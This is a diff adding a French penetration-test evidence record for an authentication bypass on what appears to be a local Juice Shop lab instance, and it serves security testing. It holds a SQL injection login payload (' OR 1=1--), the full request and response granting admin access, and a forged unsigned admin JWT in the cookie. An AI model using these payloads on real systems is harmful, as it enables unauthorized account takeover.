@@ -1,0 +1,37 @@
+=== PREUVE T06 — contournement authentification ===
+Date (UTC)   : 2026-12-02T18:43:54Z
+Cible        : http://127.0.0.1:3000
+Compte       : -
+Outil        : script Python (requests) — à rejouer dans Caido Replay / Burp Repeater
+Référentiel  : A05:2025 Injection
+Observation  : payload "' OR 1=1--" -> compte obtenu : admin@juice-sh.op (rôle admin)
+Verdict      : VULNÉRABLE
+
+--- REQUÊTE ---
+POST http://127.0.0.1:3000/rest/user/login HTTP/1.1
+User-Agent: python-requests/2.33.0
+Accept-Encoding: gzip, deflate
+Accept: */*
+Connection: keep-alive
+Cookie: token=eyJhbGciOiAibm9uZSIsICJ0eXAiOiAiSldUIn0.eyJkYXRhIjogeyJpZCI6IDEsICJlbWFpbCI6ICJhZG1pbkBqdWljZS1zaC5vcCIsICJyb2xlIjogImFkbWluIn0sICJpYXQiOiAxNzk2MjM3MDM0LCAiZXhwIjogMTc5NjI0MDYzNH0.
+Content-Length: 40
+Content-Type: application/json
+
+{"email": "' OR 1=1--", "password": "x"}
+
+--- RÉPONSE ---
+HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Content-Length: 784
+ETag: W/"310-rp7yf5WIRRa57Gt0uZH9zNrLXVA"
+Vary: Accept-Encoding
+Date: Wed, 02 Dec 2026 18:43:54 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+{"authentication":{"token":"eyJ0eXAiOiJKV1QiLCJhbGci…[TRONQUÉ]","bid":1,"umail":"admin@juice-sh.op"}}
